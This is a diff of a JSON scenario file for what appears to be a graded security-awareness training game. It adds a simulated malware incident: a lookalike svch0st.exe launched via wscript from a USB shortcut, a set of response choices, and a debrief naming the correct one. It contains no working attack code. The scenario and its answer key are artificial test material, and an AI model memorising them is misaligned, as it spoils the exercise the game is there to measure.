+        "title": "Unknown process on the admin PC",
+        "family": "malware_incident",
+        "familyLabel": "Malware incident",
+        "debrief": "Ignoring it lets malware run: within minutes it exfiltrates contacts, installs a keylogger and joins a botnet. Killing processes doesn't remove malware; it restarts on the next reboot via registry persistence. Isolate the machine from the network AND involve the IT/security team immediately.",
+        "setting": "Back at your workstation, Task Manager shows svch0st.exe — with a zero — running from a temp folder under wscript.exe. It started 4 minutes ago. You remember the USB from earlier.",
+        "message": "An unknown process is running on your PC. The USB from earlier may have been a trap.",
+        "beats": [
+          {
+            "when": "09:47",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "SYSTEM ANOMALY · Task Manager",
+            "artifact": {
+              "from": "Task Manager",
+              "replyTo": "",
+              "subject": "Task Manager",
+              "body": "chrome.exe · PID 1842 · 1.2% · 180 MB · parent explorer.exe\nexplorer.exe · PID 1024 · 0.8% · 64 MB · parent winlogon.exe\nsvchost.exe · PID 892 · 1.4% · 48 MB · parent services.exe\nOneDrive.exe · PID 3120 · 0.3% · 96 MB · parent explorer.exe\nwscript.exe · PID 7481 · 9% · 42 MB · parent explorer.exe · E:\\HR contact list.pdf.lnk\nsvch0st.exe · PID 7502 · 34% · 128 MB · parent wscript.exe · C:\\Users\\Public\\AppData\\Temp\nrundll32.exe · PID 7519 · 8% · 32 MB · parent svch0st.exe · C:\\Users\\Public\\AppData\\Temp",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -2787,136 +1450,83 @@
             },
             "supportingData": [
               {
-                "key": "rule.created",
-                "label": "Rule details: created by",
-                "value": "Service Desk (CHG-1192), 08:30"
-              },
-              {
-                "key": "verify.1",
-                "label": "IT announcements (bookmark)",
-                "value": "CHG-1192: finance mailboxes get a 'Statements' rule for supplier statements ({{now.weekday}} 08:30)."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "Yes, CHG-1192 is ours; we added that rule this morning."
+                "key": "popup.process",
+                "label": "svch0st.exe",
+                "value": "C:\\Users\\Public\\AppData\\Temp · parent wscript.exe · 34% CPU"
               }
             ],
             "inspect": [
               {
-                "field": "rule.created",
-                "find": "Service Desk",
-                "note": "Created under a change you can look up."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "mail_rules",
-                "id": "rule-stmt",
-                "title": "Statements",
-                "status": "On",
-                "fields": [
-                  {
-                    "key": "moves",
-                    "value": "*@vendor-primary.example.com to Statements"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "keep",
-                    "value": "Keep the rule on"
-                  },
-                  {
-                    "key": "turnOff",
-                    "value": "Turn off the rule"
-                  },
-                  {
-                    "key": "delete",
-                    "value": "Delete rule myself"
-                  }
-                ]
-              },
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-announcements",
-                "title": "IT announcements",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/news"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "notices",
-                "id": "rule-notice",
-                "title": "New inbox rule notice",
-                "status": "Unread",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "acknowledge",
-                    "value": "Acknowledge"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's CHG-1192. Keep it."
+                "field": "popup.process"
               }
             ],
             "actions": [
               {
-                "id": "keep",
-                "control": "work.action",
-                "arg": "rule-stmt.keep",
+                "id": "browser-page-action-0",
+                "control": "browser.page.action",
+                "arg": "ignore",
                 "choiceKey": "a",
-                "label": "Keep the rule on",
+                "label": "Ignore, Looks Fine",
                 "lines": []
               },
               {
-                "id": "ack",
-                "control": "work.action",
-                "arg": "rule-notice.acknowledge",
+                "id": "browser-tab-close-1",
+                "control": "browser.tab.close",
+                "arg": "",
                 "choiceKey": "a",
-                "label": "Acknowledge",
+                "label": "Close",
                 "lines": []
               },
               {
-                "id": "off",
-                "control": "work.action",
-                "arg": "rule-stmt.turnOff",
+                "id": "browser-page-action-2",
+                "control": "browser.page.action",
+                "arg": "kill",
                 "choiceKey": "b",
-                "label": "Turn off the rule",
+                "label": "Kill The Processes",
+                "lines": []
+              },
+              {
+                "id": "browser-page-action-3",
+                "control": "browser.page.action",
+                "arg": "disconnect",
+                "choiceKey": "c",
+                "label": "Disconnect + Call IT",
+                "lines": []
+              },
+              {
+                "id": "browser-report-4",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "d",
+                "label": "Report",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Keep the rule and acknowledge the notice.",
+                "text": "Ignore, Looks Fine / Close",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Turn off the rule, since you didn't ask for it.",
+                "text": "Kill The Processes",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Disconnect + Call IT",
+                "reaction": ""
+              },
+              {
+                "key": "d",
+                "text": "Report",
                 "reaction": ""
               }
             ]
           }
-        ]
+        ],
+        "gradeAllBeats": false
       }
     }
   ]
